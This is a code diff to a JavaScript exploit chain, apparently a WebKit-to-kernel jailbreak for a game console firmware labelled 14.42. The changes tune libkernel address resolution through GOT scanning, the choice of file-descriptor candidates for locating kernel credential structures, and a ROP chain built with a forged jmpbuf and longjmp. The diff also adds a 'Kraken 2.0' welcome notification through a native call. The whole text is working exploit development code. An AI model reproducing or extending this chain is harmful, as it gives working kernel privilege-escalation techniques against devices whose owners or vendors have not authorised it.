@@ -433,9 +433,12 @@ function resolve_kernel(module) {
   const collectPage = (page, base) => {
     for (let i = 0; i < 512; i++) {
       const value = read_qword(page, i * 8);
-      // Exclude only the actual WebKit image, not the whole 128MB span: another
-      // library (libkernel) can be mapped numerically inside that span.
-      if (in_lib(value) && !(value >= module + 0x4000000 && value < module + 0x7380000)) {
+      // 14.42 tester diagnostics showed libkernel_web mapped numerically inside
+      // the WebKit image span (errno 0x80af1f890 with module 0x803fac000):
+      // range-excluding module+0x4000000..0x7380000 dropped errno and the
+      // whole libkernel cluster (cE=0), removing mprotect slot 0x33d0. Keep all
+      // lib-range GOT values; clusterAround anchors on errno/slot 14.
+      if (in_lib(value)) {
         allExternal.push({ slot: base + i * 8, value });
       }
     }
@@ -455,7 +458,8 @@ function resolve_kernel(module) {
   };
   const cluster14 = clusterAround(14 * 8);
   const clusterErrno = clusterAround(0x2950);
-  const lkEntries = clusterErrno.length ? clusterErrno : cluster14;
+  const p12ClusterOk = (c) => c.length >= 10 && c.length <= 120 && (c[c.length - 1].value - c[0].value) <= 0x60000;
+  const lkEntries = p12ClusterOk(clusterErrno) ? clusterErrno : (p12ClusterOk(cluster14) ? cluster14 : (clusterErrno.length ? clusterErrno : cluster14));
   const lk_entry = lkEntries.length ? lkEntries[0].value : 0;
   const lj_delta = longjmp_fn - setjmp_fn;
   beacon(
@@ -1685,10 +1689,18 @@ async function boot_native_stage(handoff) {
     p12fdPushF(targets.ret); p12fdPushF(targets.longjmp_fn);
     forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    for (let i = 0; i < p12fdCands.length; i++) p12fdCands[i].val = stage_view.getUint32(p12fdCands[i].res, true);
     let p12fdHit = -1, p12fdHitVal = 0;
-    for (let i = 0; i < p12fdCands.length; i++) {
-      p12fdCands[i].val = stage_view.getUint32(p12fdCands[i].res, true);
-      if (p12fdCands[i].val > p12fdHitVal) { p12fdHitVal = p12fdCands[i].val; p12fdHit = i; }
+    // Prefer real file-table slots (fd > 0). fd 0 can read a different cred-like
+    // word (0x0c... in 14.42 tester diagnostics) that beats the true f_cred
+    // low32 (0x05...), selecting an unmapped target slot and failing pipe2.
+    for (const p12fdSkipZero of [true, false]) {
+      for (let i = 0; i < p12fdCands.length; i++) {
+        const c = p12fdCands[i];
+        if (p12fdSkipZero && c.fd === 0) continue;
+        if (c.val > p12fdHitVal) { p12fdHitVal = c.val; p12fdHit = i; }
+      }
+      if (p12fdHit >= 0 && p12fdHitVal > 0x10000) break;
     }
     const p12fdCandLog = p12fdCands.map((c, i) => `${i}:e${c.ei}k${c.k}fd${c.fd}=${hex32(c.val)}`).join(',');
     probePost('p12fd-fgetfl', `entries=${p12fdEntries.length}|tested=${p12fdTestCount}|hit=${p12fdHit}|hitVal=0x${hex32(p12fdHitVal)}|cands=${p12fdCandLog}`);
@@ -4224,6 +4236,24 @@ function p12DynScan(base, size) {
   return out + '|none';
 }
 const p12FsSummary = `dev=${hex32(p12FsDevFd)}|root=${hex32(p12FsRootFd)}|sys=${hex32(p12FsSystemFd)}|user=${hex32(p12FsUserFd)}|data=${hex32(p12FsDataFd)}|app0=${hex32(p12FsApp0Fd)}|tmp=${hex32(p12FsTmpFd)}|save=${hex32(p12FsSaveFd)}|av=${hex32(p12FsAvFd)}|devrd=${hex32(p12FsDevRd)}|userrd=${hex32(p12FsUserRd)}|avrd=${hex32(p12FsAvRd)}|usys=${hex32(p12FsUsysFd)}|usysrd=${hex32(p12FsUsysRd)}|uhome=${hex32(p12FsUhomeFd)}|uhomerd=${hex32(p12FsUhomeRd)}|uhid=${hex32(p12FsUhidFd)}|uhidrd=${hex32(p12FsUhidRd)}|wk=${hex32(p12FsWkFd)}|wkrd=${hex32(p12FsWkRd)}`;
+if (p12LkBase) {
+  try {
+    const p12WelcomeOff = 0x1F000;
+    for (let p12Wi = 0; p12Wi < 0xc30; p12Wi++) stage_raw[p12WelcomeOff + p12Wi] = 0;
+    stage_view.setUint32(p12WelcomeOff + 0x10, 0xffffffff, true);
+    stage_view.setUint32(p12WelcomeOff + 0x2c, 1, true);
+    const p12Welcome = 'Welcome to Kraken 2.0!';
+    for (let p12Wj = 0; p12Wj < p12Welcome.length; p12Wj++) stage_raw[p12WelcomeOff + 0x2d + p12Wj] = p12Welcome.charCodeAt(p12Wj) & 0x7f;
+    stage_raw[p12WelcomeOff + 0x2d + p12Welcome.length] = 0;
+    const p12NotifyOff = (typeof impl !== 'undefined' && impl && ('lk_notify' in impl)) ? impl.lk_notify : 0x49a0;
+    const p12NotifyRet = native_call(p12LkBase + BigInt(p12NotifyOff), [0, BigInt(stage.backing + p12WelcomeOff), 0xc30, 0], RESULT_OFF);
+    probePost('p12welcome', `ok=1|addr=0x${(p12LkBase + BigInt(p12NotifyOff)).toString(16)}|ret=0x${hex64(p12NotifyRet)}`);
+  } catch (p12WelcomeErr) {
+    probePost('p12welcome', `ok=0|err=${String((p12WelcomeErr && p12WelcomeErr.message) || p12WelcomeErr).slice(0, 80)}`);
+  }
+} else {
+  probePost('p12welcome', 'ok=0|err=no-lkbase');
+}
 verdict(`P12FD_GPU_WRITE|payloadWr=0x${hex32(p12GpPayloadWr)}|leafWr=0x${hex32(p12GpLeafWr)}|io=0x${hex32(p12GpSub)}|ns=0x${hex32(p12GpWait)}|drain=0x${hex32(p12GpDrainRd)}|restoreWr=0x${hex32(p12GpRestoreWr)}|restoreVal=0x${p12GpRestoreVal.toString(16)}|expect=0x${p12GpuLeaf.toString(16)}|jx=0x${p12JxMem.toString(16)}|jxOk=${p12JxMem === 0x1122334455667788n ? 1 : 0}|modRv=0x${hex32(p12JxRv659)}|modN=${p12JxModN}|fs=${p12FsSummary}`, (p12GpPayloadWr === 0x400 && p12GpLeafWr === 8 && p12GpRestoreWr === 8 && p12GpRestoreVal === p12GpuLeaf && p12JxMem === 0x1122334455667788n && p12JxRv659 === 0 && p12JxModN > 0) ? 'pass' : 'fail');
 return;
   } catch (error) {
